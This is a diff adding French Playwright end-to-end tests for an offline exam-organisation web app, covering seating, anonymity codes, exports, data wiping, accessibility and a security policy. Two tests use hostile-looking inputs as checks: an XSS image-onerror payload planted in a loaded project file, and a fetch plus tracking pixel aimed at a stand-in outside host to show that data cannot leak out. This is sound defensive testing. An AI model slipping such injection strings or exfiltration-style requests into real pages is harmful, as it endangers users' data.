@@ -1,0 +1,223 @@
+// Tests de bout en bout dans Chromium (npm run test:e2e).
+// En local : CHROME_PATH=/chemin/vers/chrome npm run test:e2e
+// En CI : `npx playwright install --with-deps chromium` puis npm run test:e2e
+const test = require('node:test');
+const assert = require('node:assert/strict');
+const http = require('http');
+const fs = require('fs');
+const os = require('os');
+const path = require('path');
+const { chromium } = require('playwright');
+
+const root = path.join(__dirname, '..', '..');
+const TYPES = { '.html': 'text/html', '.js': 'text/javascript', '.css': 'text/css', '.svg': 'image/svg+xml', '.woff2': 'font/woff2', '.ttf': 'font/ttf' };
+let server, base, browser;
+
+test.before(async () => {
+    server = http.createServer((req, res) => {
+        const p = path.join(root, decodeURIComponent(req.url.split('?')[0]).replace(/^\/$/, '/index.html'));
+        if (!p.startsWith(root) || !fs.existsSync(p) || fs.statSync(p).isDirectory()) { res.writeHead(404); return res.end(); }
+        res.writeHead(200, { 'Content-Type': TYPES[path.extname(p)] || 'application/octet-stream' });
+        fs.createReadStream(p).pipe(res);
+    });
+    await new Promise(r => server.listen(0, '127.0.0.1', r));
+    base = `http://127.0.0.1:${server.address().port}/index.html`;
+    browser = await chromium.launch(process.env.CHROME_PATH ? { executablePath: process.env.CHROME_PATH, args: ['--no-sandbox'] } : {});
+});
+test.after(async () => { await browser.close(); server.close(); });
+
+async function ouvrir(options = {}) {
+    const ctx = await browser.newContext({ viewport: { width: 1280, height: 800 }, acceptDownloads: true, ...options });
+    const page = await ctx.newPage();
+    const erreurs = [], externes = [];
+    page.on('pageerror', e => erreurs.push(String(e)));
+    // requêtes réellement parties (celles bloquées par la politique de sécurité n'aboutissent pas)
+    page.on('requestfinished', r => { if (!/^(http:\/\/127\.0\.0\.1|data:|blob:)/.test(r.url())) externes.push(r.url()); });
+    page.on('dialog', d => d.accept());
+    await page.goto(base);
+    await page.waitForFunction(() => typeof window.cleanDB === 'function');
+    return { ctx, page, erreurs, externes };
+}
+const sections = page => page.evaluate(() => [...document.querySelectorAll('.content .section')].map(s => s.id));
+const aller = (page, id) => page.evaluate(id => nav(id, document.querySelector(`[onclick*="'${id}'"]`) || document.createElement('button')), id);
+function fichierTemp(nom, contenu) { const p = path.join(os.tmpdir(), nom); fs.writeFileSync(p, contenu); return p; }
+
+test('les écrans s\'ouvrent sans erreur ni requête vers Internet', async () => {
+    const { ctx, page, erreurs, externes } = await ouvrir();
+    const ids = await sections(page);
+    assert.ok(ids.length >= 30, `${ids.length} sections`);
+    for (const id of ids) { await aller(page, id); }
+    assert.deepEqual(erreurs, []);
+    assert.deepEqual(externes, []);
+    await ctx.close();
+});
+
+test('un fichier projet piégé ne s\'exécute pas', async () => {
+    const { ctx, page, erreurs } = await ouvrir();
+    const piege = '<img src=x onerror="window.__xss=1">';
+    const f = fichierTemp('piege.data', JSON.stringify({
+        config: { schoolName: piege }, students: [{ id: 'S1', nom: piege, prenom: piege, classe: '3A' }],
+        rooms: [{ id: 'R1', nom: piege, capacite: 10 }], teachers: [{ id: 'T1', nom: piege, prenom: 'X', matiere: piege }],
+        distribution: { [piege]: [{ id: 'S1' }] }
+    }));
+    await page.setInputFiles('#loadInput', f);
+    await page.waitForTimeout(800);
+    for (const id of ['data-eleves', 'data-salles', 'data-profs', 'organization', 'planning-rooms', 'dashboard']) await aller(page, id);
+    assert.equal(await page.evaluate(() => window.__xss || null), null);
+    assert.deepEqual(erreurs, []);
+    await ctx.close();
+});
+
+test('un fichier qui n\'est pas un projet est refusé sans perdre le projet en cours', async () => {
+    const { ctx, page } = await ouvrir();
+    await page.evaluate(() => { DB.students.push({ id: 'K1', nom: 'GARDÉ', prenom: 'A', classe: '3A' }); });
+    await page.setInputFiles('#loadInput', fichierTemp('faux.data', '[1,2,3]'));
+    await page.waitForTimeout(500);
+    assert.equal(await page.evaluate(() => DB.students.length), 1);
+    await ctx.close();
+});
+
+test('répartition : 600 élèves placés, lecteur et scripteur seuls en salle individuelle', async () => {
+    const { ctx, page, erreurs } = await ouvrir();
+    const r = await page.evaluate(() => {
+        for (let i = 0; i < 600; i++) DB.students.push({ id: 'S' + i, nom: 'NOM' + String(i).padStart(3, '0'), prenom: 'P', classe: '3' + 'ABCDEFGH'[i % 8], tt: i % 25 === 0, labels: i === 5 ? ['SCRIPT'] : i === 7 ? ['LECT'] : i % 40 === 0 ? ['ORDI'] : [] });
+        for (let i = 0; i < 25; i++) DB.rooms.push({ id: 'R' + i, nom: 'Salle ' + (100 + i), capacite: 26, isTT: i < 2, isAmen: i === 1 || i === 2 });
+        DB.rooms.push({ id: 'I1', nom: 'Bureau A', capacite: 1, isSolo: true }, { id: 'I2', nom: 'Bureau B', capacite: 1, isSolo: true });
+        wizData.selectedTTIds = DB.students.filter(s => s.tt).map(s => normalizeStudentId(s.id));
+        document.body.insertAdjacentHTML('beforeend', '<div hidden><input type=radio name=wizSortMode value=alpha checked><input type=radio name=wizFillTT value=balanced checked><input type=radio name=wizFillStd value=balanced checked></div>');
+        const t = performance.now(); executeDistribution(); const ms = performance.now() - t;
+        const places = Object.entries(DB.distribution).filter(([k]) => k !== 'Zone Tampon').reduce((n, [, l]) => n + l.length, 0);
+        return { ms, places, a: DB.distribution['Bureau A'].map(s => s.labels[0]), b: DB.distribution['Bureau B'].map(s => s.labels[0]) };
+    });
+    assert.ok(r.ms < 1000, `${r.ms} ms`);
+    assert.equal(r.places, 600);
+    assert.deepEqual([...r.a, ...r.b].sort(), ['LECT', 'SCRIPT']);
+    assert.deepEqual(erreurs, []);
+    await ctx.close();
+});
+
+test('anonymat : 700 élèves sans classe, codes uniques, page réactive', async () => {
+    const { ctx, page } = await ouvrir();
+    await page.evaluate(() => { for (let i = 0; i < 700; i++) DB.students.push({ id: 'A' + i, nom: 'N' + i, prenom: 'P', classe: '' }); generateAnonymityCodes(); });
+    await page.click('#sc-ok');
+    const r = await page.evaluate(() => { const c = DB.students.map(s => s.anonymat); return { n: new Set(c).size, ex: c[0] }; });
+    assert.equal(r.n, 700);
+    assert.match(r.ex, /^DNB\d{4}-\d{4}$/);
+    await ctx.close();
+});
+
+test('réouverture : une correction de nom apparaît dans la répartition', async () => {
+    const { ctx, page } = await ouvrir();
+    const f = fichierTemp('repart.data', JSON.stringify({
+        config: {}, students: [{ id: 'S1', nom: 'MARTIN', prenom: 'Léa', classe: '3A' }], rooms: [{ id: 'R1', nom: 'Salle 1', capacite: 10 }],
+        distribution: { 'Salle 1': [{ id: 'S1', nom: 'MARTIN', prenom: 'Léa', classe: '3A' }] }
+    }));
+    await page.setInputFiles('#loadInput', f);
+    await page.waitForTimeout(600);
+    await page.evaluate(() => editStudent('S1'));
+    await page.fill('#fen-nom', 'Martin-Durand');
+    await page.click('.fen-form button[type=submit]');
+    assert.equal(await page.evaluate(() => DB.distribution['Salle 1'][0].nom), 'MARTIN-DURAND');
+    await ctx.close();
+});
+
+test('oral : pauses et langues réaffichées après ouverture d\'un projet', async () => {
+    const { ctx, page } = await ouvrir();
+    const f = fichierTemp('oral.data', JSON.stringify({
+        config: {}, students: [], oralConfig: { general: { date: '2027-06-10' }, pauses: [{ start: '12:00', end: '13:30', label: 'Déjeuner' }], languages: ['Espagnol'], distribution: {}, students: [], teachers: [] }
+    }));
+    await page.setInputFiles('#loadInput', f);
+    await page.waitForTimeout(600);
+    await aller(page, 'sec-oral-config');
+    const txt = await page.locator('#sec-oral-config').innerText();
+    assert.ok(txt.includes('Déjeuner'), 'pause affichée');
+    assert.ok(txt.includes('Espagnol'), 'langue affichée');
+    await ctx.close();
+});
+
+test('convocation élève : l\'oral V2 apparaît', async () => {
+    const { ctx, page, erreurs } = await ouvrir();
+    await page.evaluate(() => {
+        DB.students = [{ id: 'S1', nom: 'MARTIN', prenom: 'Léa', classe: '3A', grades: {} }];
+        DB.rooms = [{ id: 'R1', nom: 'Salle 12', capacite: 20 }]; DB.distribution = { 'Salle 12': [DB.students[0]] };
+        DB.oralConfig.general = { date: '2027-06-10' };
+        DB.oralConfig.teachers = [{ id: 'x', nom: 'DURAND', prenom: 'Paul', jury: '2', salle: 'B104' }];
+        DB.oralConfig.distribution = { '2': [{ students: [{ id: 'o1', nom: 'Martin', prenom: 'Léa' }], startTime: '09:15', endTime: '09:30' }] };
+    });
+    assert.deepEqual(await page.evaluate(() => { const a = getStudentOralAssignment(DB.students[0]); return [a.time, a.juryName, a.room]; }), ['09:15', '2', 'B104']);
+    const dl = page.waitForEvent('download');
+    await page.evaluate(() => exportConvocationStudents('S1'));
+    await page.click('#sc-ok');
+    const d = await dl;
+    assert.match(d.suggestedFilename(), /\.pdf$/i);
+    assert.deepEqual(erreurs, []);
+    await ctx.close();
+});
+
+test('effacement : toutes les données du navigateur supprimées', async () => {
+    const { ctx, page } = await ouvrir();
+    await page.evaluate(() => { DB.students.push({ id: 'S1', nom: 'X', prenom: 'Y' }); autoSave(); createNamedBackup('t'); });
+    assert.ok((await page.evaluate(() => Object.keys(localStorage))).length >= 2);
+    await page.click('.btn-wipe');
+    await page.fill('#wipe-confirm', 'EFFACER');
+    await Promise.all([page.waitForNavigation(), page.click('[data-wipe=ok]')]);
+    await page.waitForTimeout(800);
+    assert.deepEqual(await page.evaluate(() => Object.keys(localStorage).filter(k => k !== 'DNB_DarkMode')), []);
+    await ctx.close();
+});
+
+test('mobile 390 px : aucun écran ne déborde horizontalement', async () => {
+    const { ctx, page } = await ouvrir({ viewport: { width: 390, height: 800 } });
+    const trop = [];
+    for (const id of await sections(page)) {
+        await aller(page, id);
+        const w = await page.evaluate(() => document.documentElement.scrollWidth);
+        if (w > 392) trop.push(`${id}:${w}`);
+    }
+    assert.deepEqual(trop, []);
+    await ctx.close();
+});
+
+test('accessibilité : aucune violation critique ou sérieuse (axe-core)', async () => {
+    const { ctx, page } = await ouvrir();
+    await page.addScriptTag({ path: require.resolve('axe-core/axe.min.js') });
+    const problemes = [];
+    for (const id of ['dashboard', 'config', 'data-eleves', 'data-salles', 'organization', 'planning-profs', 'res-simul', 'sec-oral-jurys']) {
+        await aller(page, id);
+        await page.waitForTimeout(250);
+        const v = await page.evaluate(async () => (await axe.run(document, { runOnly: ['wcag2a', 'wcag2aa'] })).violations
+            .filter(x => x.impact === 'critical' || x.impact === 'serious').map(x => `${x.id} (${x.nodes.length}) ${x.nodes[0].target.join(' ')}`));
+        v.forEach(x => problemes.push(`${id}: ${x}`));
+    }
+    assert.deepEqual(problemes, []);
+    await ctx.close();
+});
+
+test('politique de sécurité : aucune donnée ne peut partir vers un site extérieur', async () => {
+    const { ctx, page, externes } = await ouvrir();
+    const r = await page.evaluate(async () => {
+        let fetchBloque = false;
+        try { await fetch('https://exemple-exterieur.invalid/fuite?x=1'); } catch (e) { fetchBloque = true; }
+        const img = new Image(); img.src = 'https://exemple-exterieur.invalid/pixel.gif';
+        await new Promise(r => setTimeout(r, 300));
+        return { fetchBloque };
+    });
+    assert.equal(r.fetchBloque, true);
+    assert.deepEqual(externes, [], 'aucune requête externe partie');
+    await ctx.close();
+});
+
+test('exports Excel, PDF, Excel anonyme et PowerPoint fonctionnent', async () => {
+    const { ctx, page, erreurs } = await ouvrir();
+    await page.evaluate(() => {
+        for (let i = 0; i < 20; i++) DB.students.push({ id: 'S' + i, nom: 'N' + i, prenom: 'P', classe: '3A', sexe: i % 2 ? 'M' : 'F', grades: { fr: 12, math: 11, hg: 10, svt: 12, pc: 13, oral: 14, genAvg: 12 } });
+        DB.rooms = [{ id: 'R1', nom: 'Salle 1', capacite: 30 }]; DB.distribution = { 'Salle 1': [...DB.students] };
+    });
+    for (const [appel, motif] of [['exportSignXLSX', /\.xlsx$/], ['exportSignPDF', /\.pdf$/], ['exportAnonymousGradeSheet', /\.xlsx$/], ['exportDatavisPPTX', /\.pptx$/]]) {
+        const dl = page.waitForEvent('download', { timeout: 20000 });
+        await page.evaluate(a => setTimeout(() => window[a](), 0), appel);
+        assert.match((await dl).suggestedFilename(), motif, appel);
+    }
+    assert.deepEqual(erreurs, []);
+    await ctx.close();
+});
